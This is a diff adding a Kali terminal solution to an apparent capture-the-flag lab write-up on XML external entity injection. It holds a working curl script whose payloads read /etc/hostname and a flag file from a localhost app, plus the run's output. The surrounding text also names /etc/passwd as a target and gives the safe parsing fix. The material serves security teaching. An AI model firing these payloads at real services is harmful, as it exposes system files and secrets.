@@ -133,6 +133,41 @@ $ python3 solves/s22_xxe.py
 
 **Why it works:** `resolve_entities=True, load_dtd=True` tells lxml to honour the attacker's DTD. Safe parsing disables DTDs entirely (`defusedxml`, or `resolve_entities=False`).
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s22 -->
+_File: `challenges/web/scripts/lab/solves/s22_xxe.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 22 XXE from a Kali terminal: POST XML with curl --data-binary; first an internal entity, then file://.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+U=http://localhost:5000/xml/import
+F=$(cd ../secret && pwd)/xxe_flag.txt          # in a real challenge: /etc/passwd, /flag, the app's path from errors
+curl -s --data-binary '<?xml version="1.0"?><!DOCTYPE d [<!ENTITY t "expanded!">]><items><name>&t;</name></items>' $U; echo
+curl -s --data-binary '<?xml version="1.0"?><!DOCTYPE d [<!ENTITY x SYSTEM "file:///etc/hostname">]><items><name>&x;</name></items>' $U; echo
+curl -s --data-binary "<?xml version=\"1.0\"?><!DOCTYPE d [<!ENTITY x SYSTEM \"file://$F\">]><items><name>&x;</name></items>" $U | tee /tmp/wk/w22; echo
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w22 | head -1)"
+```
+<!-- END demo-kali s22 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s22 -->
+```text
+$ bash solves/s22_xxe.sh
+{"imported":["expanded!"]}
+
+{"imported":["vm\n"]}
+
+{"imported":["FLAG{external_entities_read_files}\n"]}
+
+[+] FLAG: FLAG{external_entities_read_files}
+```
+<!-- END demo-kali-output s22 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
